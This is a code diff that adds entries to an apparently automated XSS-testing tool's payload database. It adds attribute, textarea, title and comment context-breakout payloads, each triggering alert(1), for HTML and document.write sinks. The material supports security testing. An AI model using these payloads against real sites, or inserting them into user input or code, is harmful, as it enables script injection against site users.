@@ -1204,6 +1204,18 @@ const DEFAULT_TYPE_DB = {
         { name: 'svg-onload',     trigger: 'contains', payload: '<svg onload=alert(1)>' },
         { name: 'iframe-srcdoc',  trigger: 'contains', payload: '<iframe srcdoc="<img src=x onerror=alert(1)>"></iframe>' },
         { name: 'attr-breakout',  trigger: 'contains', payload: '" onerror="alert(1)' },
+        // Context breakouts. Every candidate is concretely verified by the
+        // HTML execution oracle (consumers/poc-oracle.js), so a payload that
+        // lands inside an attribute value / raw-text element / comment where
+        // it is inert is rejected and the next shape is tried.
+        { name: 'attr-close-tag',      trigger: 'contains', payload: '"><img src=x onerror=alert(1)>' },
+        { name: 'attr-autofocus',      trigger: 'contains', payload: '" autofocus tabindex=1 onfocus="alert(1)' },
+        { name: 'attr-sq-close-tag',   trigger: 'contains', payload: '\'><img src=x onerror=alert(1)>' },
+        { name: 'attr-sq-autofocus',   trigger: 'contains', payload: '\' autofocus tabindex=1 onfocus=\'alert(1)' },
+        { name: 'attr-unquoted-autofocus', trigger: 'contains', payload: 'x autofocus tabindex=1 onfocus=alert(1) ' },
+        { name: 'textarea-breakout',   trigger: 'contains', payload: '</textarea><img src=x onerror=alert(1)>' },
+        { name: 'title-breakout',      trigger: 'contains', payload: '</title><img src=x onerror=alert(1)>' },
+        { name: 'comment-breakout',    trigger: 'contains', payload: '--><img src=x onerror=alert(1)>' },
       ],
     },
     // document.write / writeln: streaming parser; <script> DOES
@@ -1212,6 +1224,10 @@ const DEFAULT_TYPE_DB = {
       attempts: [
         { name: 'script-tag',  trigger: 'contains', payload: '<script>alert(1)</script>' },
         { name: 'img-onerror', trigger: 'contains', payload: '<img src=x onerror=alert(1)>' },
+        { name: 'attr-close-tag',    trigger: 'contains', payload: '"><img src=x onerror=alert(1)>' },
+        { name: 'attr-autofocus',    trigger: 'contains', payload: '" autofocus tabindex=1 onfocus="alert(1)' },
+        { name: 'attr-sq-close-tag', trigger: 'contains', payload: '\'><img src=x onerror=alert(1)>' },
+        { name: 'attr-sq-autofocus', trigger: 'contains', payload: '\' autofocus tabindex=1 onfocus=\'alert(1)' },
       ],
     },
     // URL-valued sinks (location.href, iframe.src, anchor.href,
